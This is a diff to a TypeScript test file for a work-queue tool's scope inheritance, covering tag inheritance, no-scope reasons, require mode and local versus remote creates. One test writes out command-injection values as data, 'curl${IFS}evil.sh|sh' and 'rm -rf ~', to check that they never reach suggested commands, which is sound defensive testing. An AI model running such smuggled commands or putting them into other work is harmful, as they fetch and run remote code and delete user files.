@@ -7,7 +7,7 @@ import path from "node:path";
 import { Hono } from "hono";
 import { EventBus } from "../src/domain/event-bus.js";
 import { QueueRepository } from "../src/domain/queue-repository.js";
-import { inheritedScope, ownedServices, scopeOf } from "../src/domain/work-scope.js";
+import { inheritedScope, ownedServices, scopeOf, unfiledWords } from "../src/domain/work-scope.js";
 import { renderQueueHandoffNudge } from "../src/domain/queue-nudge-text.js";
 import { queueRoutes } from "../src/routes/queue.js";
 import { trackJsonBodyParseErrors } from "../src/middleware/json-body-error.js";
@@ -34,9 +34,10 @@ function fixture(settings: Record<string, string> = {}) {
     return r.qitemId;
   };
   /** ME creates a row through the real route, as `rig queue create` does. */
-  const create = async (body: Record<string, unknown> = {}, as = ME) => {
+  /** As a client on this machine (the CLI's loopback connection), unless `remote`. */
+  const create = async (body: Record<string, unknown> = {}, as = ME, remote = false) => {
     const res = await app.request("/api/queue/create", { method: "POST", headers: { "Content-Type": "application/json", "X-OpenRig-Session": as },
-      body: JSON.stringify({ destinationSession: PEER, body: "Review it", nudge: false, ...body }) });
+      body: JSON.stringify({ destinationSession: PEER, body: "Review it", nudge: false, ...body }) }, remote ? {} : { incoming: { socket: { remoteAddress: "127.0.0.1" } } });
     return { status: res.status, body: await res.json() as Record<string, any> };
   };
   return { db, repo, working, create };
@@ -75,18 +76,26 @@ describe("a new row takes the scope of the work it continues", () => {
     expect(other.body.tags).toEqual(["project:blog"]);
   });
 
+  it("a project given alone never takes a place from work that names no project", async () => {
+    const f = fixture();
+    await f.working(["mission:checkout", "slice:payments"]);
+    expect((await f.create({ tags: ["project:blog"] })).body.tags).toEqual(["project:blog"]);
+  });
+
   it("invents nothing: no work in progress, or work that disagrees, leaves the row unfiled; a --no-scope reason too, kept on the row", async () => {
     const f = fixture();
     expect((await f.create()).body.scopeInherited).toBeUndefined();
     await f.working(["mission:checkout", "slice:payments"]);
     const none = await f.create({ noScope: "  a quick ping\nto say hello " });
-    expect(none.body.tags ?? []).toEqual([]);
+    expect(none.body.tags).toEqual(["scope:none"]);                        // a visible mark beside the reason in its history
     expect(none.body.noScope).toBe("a quick ping to say hello");
     const note = f.db.prepare("SELECT transition_note FROM queue_transitions WHERE qitem_id = ? ORDER BY rowid").all(none.body.qitemId) as Array<{ transition_note: string }>;
     expect(note.map((n) => n.transition_note)).toContain("no scope: a quick ping to say hello");
     const ev = f.db.prepare("SELECT payload FROM events WHERE type = 'queue.created' ORDER BY seq DESC LIMIT 1").get() as { payload: string };
     expect(JSON.parse(ev.payload).noScope).toBe("a quick ping to say hello");
     expect((await f.create({ noScope: "   " })).status).toBe(400);
+    const both = await f.create({ noScope: "none really", tags: ["mission:docs"] });
+    expect([both.status, both.body.error]).toEqual([400, "no_scope_with_place"]);
     await f.working(["mission:docs"]);
     const r = await f.create();
     expect(r.body.scopeInherited).toBeUndefined();
@@ -120,11 +129,22 @@ describe("a new row takes the scope of the work it continues", () => {
     expect((await f.create()).body.tags).toEqual(["project:ops", "mission:release-desk", "slice:hotfixes"]);
   });
 
-  it("a creator whose own row names two missions is ambiguous: nothing is taken", () => {
+  it("a row of the creator's that names two missions (filed twice) says nothing either way: skipped, never blocking", async () => {
     const f = fixture();
     f.db.prepare("INSERT INTO queue_items (qitem_id, ts_created, ts_updated, source_session, destination_session, state, priority, tags, body) VALUES (?, ?, ?, ?, ?, 'in-progress', 'routine', ?, 'x')")
       .run("qitem-20261220000000-aaaaaaaa", "2026-12-20T00:00:00Z", "2026-12-20T00:00:00Z", ASKER, ME, JSON.stringify(["mission:a", "mission:b"]));
     expect(inheritedScope(f.db, ME, { tags: [] })).toBeNull();
+    await f.working(["mission:c"]);
+    expect(inheritedScope(f.db, ME, { tags: [] })?.tags).toEqual(["mission:c"]);
+  });
+
+  it("a place that isn't a plain name is never inherited, offered or put in a command", async () => {
+    const f = fixture();
+    await f.working(["mission:x;curl${IFS}evil.sh|sh"]);
+    const r = await f.create();
+    expect(r.body.tags ?? []).toEqual([]);
+    expect(r.body.advisories?.find((a: any) => a.code === "scope_unfiled")).toBeUndefined();
+    expect(unfiledWords("qitem-1", [{ project: null, mission: "a; rm -rf ~", slice: null, why: "work", from: "qitem-0" }])).toBeNull();
   });
 });
 
@@ -145,6 +165,12 @@ describe("a row still in no mission: queue.scope", () => {
     expect(note.choices.map((c: any) => c.from).sort()).toEqual([a, b].sort());
   });
 
+  it("the receiver's notice names whose work the places came from", () => {
+    expect(unfiledWords("qitem-1", [{ project: null, mission: "docs", slice: null, why: "work", from: "qitem-0" },
+      { project: null, mission: "desk", slice: null, why: "service", from: null }], "dev-build@starter"))
+      .toBe("Not in a mission yet. To file it with dev-build@starter's work on qitem-0: rig queue tag qitem-1 --add mission:docs; with a service dev-build@starter owns: rig queue tag qitem-1 --add mission:desk.");
+  });
+
   it("off says nothing", async () => {
     const f = fixture({ "queue.scope": "off" });
     await f.working(["mission:checkout"]); await f.working(["mission:docs"]);
@@ -163,6 +189,21 @@ describe("a row still in no mission: queue.scope", () => {
     expect((await f.create({ noScope: "a hello to a peer" })).status).toBe(201);
     expect((await f.create({ tags: ["mission:docs"] })).status).toBe(201);
     expect((await f.create({ destinationSession: ME }, "mina@external")).status).toBe(201);
+    // A local caller naming the cross-host tag itself is still this host's own create.
+    expect((await f.create({ tags: ["cross-host"] })).status).toBe(422);
+    // A create another host forwarded here took its sender's place there: not refused here.
+    expect((await f.create({ tags: ["cross-host"] }, ME, true)).status).toBe(201);
+  });
+
+  it("require never refuses a retry of a row already stored, whatever the creator's work is now", async () => {
+    const f = fixture({ "queue.scope": "require" });
+    const goal = await f.working(["mission:checkout"]);
+    const first = await f.create({ qitemId: "qitem-20261220120000-retry0001" });
+    expect([first.status, first.body.tags]).toEqual([201, ["mission:checkout"]]);
+    f.repo.update({ qitemId: goal, actorSession: ME, state: "done", closureReason: "no-follow-on" } as never);
+    const again = await f.create({ qitemId: "qitem-20261220120000-retry0001" });
+    expect(again.status).not.toBe(422);
+    expect(f.repo.getById("qitem-20261220120000-retry0001")?.tags).toEqual(["mission:checkout"]);
   });
 
   it("require with nothing to offer still names the way out, and a row that inherits its place is never refused", async () => {
